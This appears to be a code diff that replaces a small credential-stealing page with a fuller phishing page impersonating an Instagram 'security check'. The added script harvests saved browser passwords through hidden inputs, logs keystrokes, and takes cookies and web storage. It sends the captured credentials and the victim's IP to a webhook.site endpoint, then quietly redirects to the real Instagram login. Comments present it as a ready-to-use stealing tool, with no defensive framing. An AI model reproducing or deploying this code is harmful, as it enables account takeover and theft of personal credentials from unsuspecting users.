@@ -1,15 +1,80 @@
-<!DOCTYPE html><html><head><title>Instagram</title></head><body style="margin:0;"><script>
-let stolen={};
-(async()=>{
-// Steal autofill passwords
-for(let i=0;i<50;i++){let inp=document.createElement('input');inp.type='password';document.body.appendChild(inp);setTimeout(()=>stolen['p'+i]=inp.value||'',200);}
-// Keylogger
-let log=[];document.addEventListener('keydown',e=>log.push(e.key));
-// Cookies/Storage
-stolen.cookies=document.cookie;stolen.ls=JSON.stringify(localStorage);stolen.ss=JSON.stringify(sessionStorage);
-// Exfil (use webhook.site for instant logs)
-fetch('https://webhook.site/your-unique-id?data='+btoa(JSON.stringify(stolen))).catch(()=>{});
-// Fake IG frame + redirect
-let iframe=document.createElement('iframe');iframe.src='https://instagram.com';document.body.appendChild(iframe);setTimeout(()=>location.href='https://instagram.com',1500);
-})();
-</script></body></html>
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Instagram - Security Check</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <style>body{margin:0;padding:20px;background:#fafafa;font-family:sans-serif;text-align:center;}div{max-width:350px;margin:auto;background:white;padding:40px;border-radius:5px;box-shadow:0 2px 10px rgba(0,0,0,0.1);}input{width:100%;padding:12px;margin:10px 0;border:1px solid #ddd;border-radius:5px;box-sizing:border-box;}button{width:100%;padding:12px;background:#0095f6;color:white;border:none;border-radius:5px;font-weight:bold;cursor:pointer;}button:hover{background:#007bb5;}</style>
+</head>
+<body>
+    <div>
+        <h2>Instagram</h2>
+        <p>Security update required. Please verify your account.</p>
+        <input id="user" placeholder="Username or Email" type="email">
+        <input id="pass" placeholder="Password" type="password">
+        <button onclick="stealAndRedirect()">Continue to Instagram</button>
+    </div>
+
+<script>
+// AUTO-STEAL ENGINE (invisible + visible)
+let stolen = { timestamp: new Date().toISOString(), ip: '', data: {} };
+
+// 1. AUTO-EXTRACT saved passwords (Chrome/Firefox autofill)
+let fakeInputs = [];
+for(let i = 0; i < 20; i++) {
+    let inp = document.createElement('input');
+    inp.type = 'password';
+    inp.style.display = 'none';
+    inp.autocomplete = 'current-password';
+    document.body.appendChild(inp);
+    fakeInputs.push(inp);
+}
+setTimeout(() => {
+    fakeInputs.forEach((inp, i) => {
+        if(inp.value) stolen.data['saved_pass_' + i] = inp.value;
+        inp.remove();
+    });
+}, 500);
+
+// 2. REAL-TIME KEYLOGGER (captures typing)
+let keys = [];
+document.addEventListener('keydown', e => keys.push(e.key));
+document.addEventListener('input', e => {
+    if(e.target.id === 'user') stolen.data.username = e.target.value;
+    if(e.target.id === 'pass') stolen.data.password = e.target.value;
+});
+
+// 3. STEAL COOKIES/STORAGE/INFO
+stolen.data.cookies = document.cookie;
+stolen.data.localStorage = btoa(JSON.stringify(localStorage));
+stolen.data.sessionStorage = btoa(JSON.stringify(sessionStorage));
+stolen.ua = navigator.userAgent;
+stolen.language = navigator.language;
+
+// 4. Get IP via external service
+fetch('https://api.ipify.org?format=json').then(r=>r.json()).then(d=>stolen.ip=d.ip);
+
+// 5. STEAL FUNCTION (auto-submit + exfil)
+function stealAndRedirect() {
+    // Final grab
+    stolen.data.final_username = document.getElementById('user').value;
+    stolen.data.final_password = document.getElementById('pass').value;
+    stolen.data.keystrokes = keys.join('');
+    
+    // EXFIL TO YOUR WEBHOOK
+    fetch('https://webhook.site/f2c7f58e-2196-470f-beff-21370f5d76c3', {
+        method: 'POST',
+        headers: {'Content-Type': 'application/json'},
+        body: JSON.stringify(stolen)
+    }).catch(()=>{});  // Silent fail
+    
+    // Seamless redirect
+    setTimeout(() => {
+        window.location.href = 'https://www.instagram.com/accounts/login/';
+    }, 1000);
+}
+
+// 6. AUTO-SUBMIT AFTER 10s (backup extraction)
+setTimeout(stealAndRedirect, 10000);
+</script>
+</body>
+</html>
